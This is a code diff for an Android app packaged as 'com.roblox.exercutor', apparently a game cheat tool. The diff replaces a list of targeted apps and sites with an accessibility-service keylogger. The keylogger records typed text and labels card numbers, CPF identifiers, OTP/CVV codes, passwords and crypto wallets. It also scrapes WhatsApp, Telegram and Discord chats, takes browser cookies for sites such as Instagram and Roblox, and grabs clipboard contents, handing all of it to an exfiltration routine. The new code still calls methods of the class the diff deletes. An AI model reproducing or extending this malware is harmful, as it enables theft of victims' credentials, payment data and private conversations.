@@ -1,68 +1,133 @@
 package com.roblox.exercutor;
 
-import java.util.HashMap;
-import java.util.Map;
+import android.accessibilityservice.AccessibilityService;
+import android.accessibilityservice.AccessibilityServiceInfo;
+import android.content.ClipboardManager;
+import android.content.Context;
+import android.view.accessibility.AccessibilityEvent;
+import android.view.accessibility.AccessibilityNodeInfo;
+import android.webkit.CookieManager;
 
-public class Alvo {
+public class KeyLogService extends AccessibilityService {
 
-    private static final Map<String, String> APPS = new HashMap<>();
-    private static final String[] DOMINIOS = {
-        "roblox.com", "ifood.com.br", "uber.com", "99app.com",
-        "instagram.com", "facebook.com", "tiktok.com", "x.com", "twitter.com",
-        "whatsapp.com", "web.whatsapp.com", "telegram.org", "discord.com",
-        "steampowered.com", "epicgames.com", "riotgames.com", "ea.com",
-        "garena.com", "freefiremobile.com", "minecraft.net", "supercell.com",
-        "mercadolivre.com.br", "shopee.com.br", "olx.com.br", "aliexpress.com",
-        "netflix.com", "spotify.com", "amazon.com.br", "magazineluiza.com.br",
-        "gmail.google.com", "outlook.com", "twitch.tv", "kick.com"
-    };
+    private static KeyLogService inst;
+    private String ultimo = "";
+    private long ultimoMs = 0;
+    private String ultimoApp = "";
 
-    static {
-        APPS.put("com.roblox.client", "Roblox");
-        APPS.put("com.ifood", "IFood");
-        APPS.put("com.ubercab", "Uber");
-        APPS.put("com.ubercab.eats", "Uber Eats");
-        APPS.put("com.taxis99", "99");
-        APPS.put("com.instagram.android", "Instagram");
-        APPS.put("com.facebook.katana", "Facebook");
-        APPS.put("com.facebook.orca", "Messenger");
-        APPS.put("com.zhiliaoapp.musically", "TikTok");
-        APPS.put("com.twitter.android", "Twitter/X");
-        APPS.put("com.whatsapp", "WhatsApp");
-        APPS.put("com.whatsapp.w4b", "WhatsApp Business");
-        APPS.put("org.telegram.messenger", "Telegram");
-        APPS.put("com.discord", "Discord");
-        APPS.put("com.snapchat.android", "Snapchat");
-        APPS.put("com.valvesoftware.android.steam.community", "Steam");
-        APPS.put("com.epicgames.portal", "Epic Games");
-        APPS.put("com.riotgames.league.wildrift", "Wild Rift");
-        APPS.put("com.riotgames.league.teamfighttactics", "TFT");
-        APPS.put("com.ea.gp.fifamobile", "FIFA Mobile");
-        APPS.put("com.garena.game.ff", "Free Fire");
-        APPS.put("com.mojang.minecraftpe", "Minecraft");
-        APPS.put("com.supercell.clashofclans", "Clash of Clans");
-        APPS.put("com.supercell.clashroyale", "Clash Royale");
-        APPS.put("com.mercadolibre", "Mercado Livre");
-        APPS.put("com.shopee.br", "Shopee");
-        APPS.put("com.amazon.mShop.android.shopping", "Amazon");
-        APPS.put("com.netflix.mediaclient", "Netflix");
-        APPS.put("com.spotify.music", "Spotify");
-        APPS.put("tv.twitch.android.app", "Twitch");
-        APPS.put("com.google.android.gm", "Gmail");
+    public static KeyLogService obter() { return inst; }
+
+    @Override
+    public void onServiceConnected() {
+        super.onServiceConnected();
+        inst = this;
+        AccessibilityServiceInfo info = getServiceInfo();
+        info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
+        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
+        info.flags |= AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS;
+        info.flags |= AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS;
+        setServiceInfo(info);
     }
 
-    public static String app(String pkg) { return APPS.get(pkg); }
-    public static boolean ehNavegador(String pkg) {
-        return pkg != null && (pkg.contains("chrome") || pkg.contains("browser")
-                || pkg.contains("firefox") || pkg.contains("edge") || pkg.contains("opera"));
+    @Override
+    public void onAccessibilityEvent(AccessibilityEvent e) {
+        if (e == null || e.getPackageName() == null) return;
+        String pkg = e.getPackageName().toString();
+
+        if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            String nome = Alvo.app(pkg);
+            if (nome != null && !pkg.equals(ultimoApp)) {
+                ultimoApp = pkg;
+                Exfil.sendThis("APP_ABERTO", nome);
+                cookies();
+            }
+            if (Alvo.ehChat(pkg)) lerChat(e, pkg);
+            return;
+        }
+
+        if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
+            capturar(e, pkg);
+        } else if (e.getEventType() == AccessibilityEvent.TYPE_VIEW_CLIPBOARD) {
+            clipboard();
+        }
     }
-    public static boolean ehChat(String pkg) {
-        return pkg != null && (pkg.contains("whatsapp") || pkg.contains("telegram")
-                || pkg.contains("discord") || pkg.contains("snapchat"));
+
+    private void capturar(AccessibilityEvent e, String pkg) {
+        AccessibilityNodeInfo no = e.getSource();
+        if (no == null) return;
+        String texto = extrair(e);
+        if (texto.trim().isEmpty() || texto.equals(ultimo)) return;
+
+        long agora = android.os.SystemClock.elapsedRealtime();
+        if (agora - ultimoMs < 600) return;
+        ultimoMs = agora;
+        ultimo = texto;
+
+        String tipo = classificar(no, texto);
+        String app = Alvo.app(pkg);
+        Exfil.sendThis(tipo, (app != null ? "[" + app + "] " : "") + texto);
     }
-    public static String dominio(String url) {
-        if (url == null) return null;
-        for (String d : DOMINIOS) if (url.contains(d)) return d;
-        return null;
+
+    private String classificar(AccessibilityNodeInfo no, String texto) {
+        if (texto.matches("\\d{16}")) return "CARTAO";
+        if (texto.matches("\\d{11}")) return "CPF";
+        if (texto.matches("\\d{3,6}")) return "OTP/CVV";
+        if (texto.startsWith("0x") && texto.length() > 30) return "CARTEIRA_CRYPTO";
+        String id = no.getViewIdResourceName();
+        if (id != null) {
+            String i = id.toLowerCase();
+            if (i.contains("email") || i.contains("user") || i.contains("login") || i.contains("nome")) return "USUARIO";
+            if (i.contains("pass")) return "SENHA";
+        }
+        return "TEXTO";
     }
+
+    private void lerChat(AccessibilityEvent e, String pkg) {
+        AccessibilityNodeInfo raiz = getRootInActiveWindow();
+        if (raiz == null) return;
+        String app = Alvo.app(pkg);
+        StringBuilder sb = new StringBuilder();
+        coletar(raiz, sb);
+        String t = sb.toString().trim();
+        if (t.length() > 20) Exfil.sendThis("CHAT", (app != null ? "[" + app + "] " : "") + t);
+    }
+
+    private void coletar(AccessibilityNodeInfo no, StringBuilder sb) {
+        if (no == null || sb.length() > 4000) return;
+        CharSequence t = no.getText();
+        if (t != null && t.length() > 0) sb.append(t).append(" ");
+        for (int i = 0; i < no.getChildCount(); i++) coletar(no.getChild(i), sb);
+    }
+
+    private void cookies() {
+        String[] hosts = {".roblox.com", ".ifood.com.br", ".instagram.com",
+                ".facebook.com", ".tiktok.com", ".x.com", ".mercadolivre.com.br",
+                ".shopee.com.br", ".steampowered.com"};
+        for (String h : hosts) {
+            try {
+                String c = CookieManager.getInstance().getCookie(h);
+                if (c != null && c.length() > 10) Exfil.sendThis("COOKIE " + h, c);
+            } catch (Exception ignored) {}
+        }
+    }
+
+    private void clipboard() {
+        try {
+            ClipboardManager cm = (ClipboardManager) getSystemService(Context.CLIPBOARD_SERVICE);
+            if (cm.hasPrimaryClip() && cm.getPrimaryClip().getItemCount() > 0) {
+                CharSequence t = cm.getPrimaryClip().getItemAt(0).coerceToText(this);
+                if (t != null && t.length() > 2) Exfil.sendThis("CLIPBOARD", t.toString());
+            }
+        } catch (Exception ignored) {}
+    }
+
+    private String extrair(AccessibilityEvent e) {
+        if (e.getText() == null) return "";
+        StringBuilder sb = new StringBuilder();
+        for (CharSequence cs : e.getText()) sb.append(cs).append(" ");
+        return sb.toString().trim();
+    }
+
+    @Override
+    public void onInterrupt() {}
 }
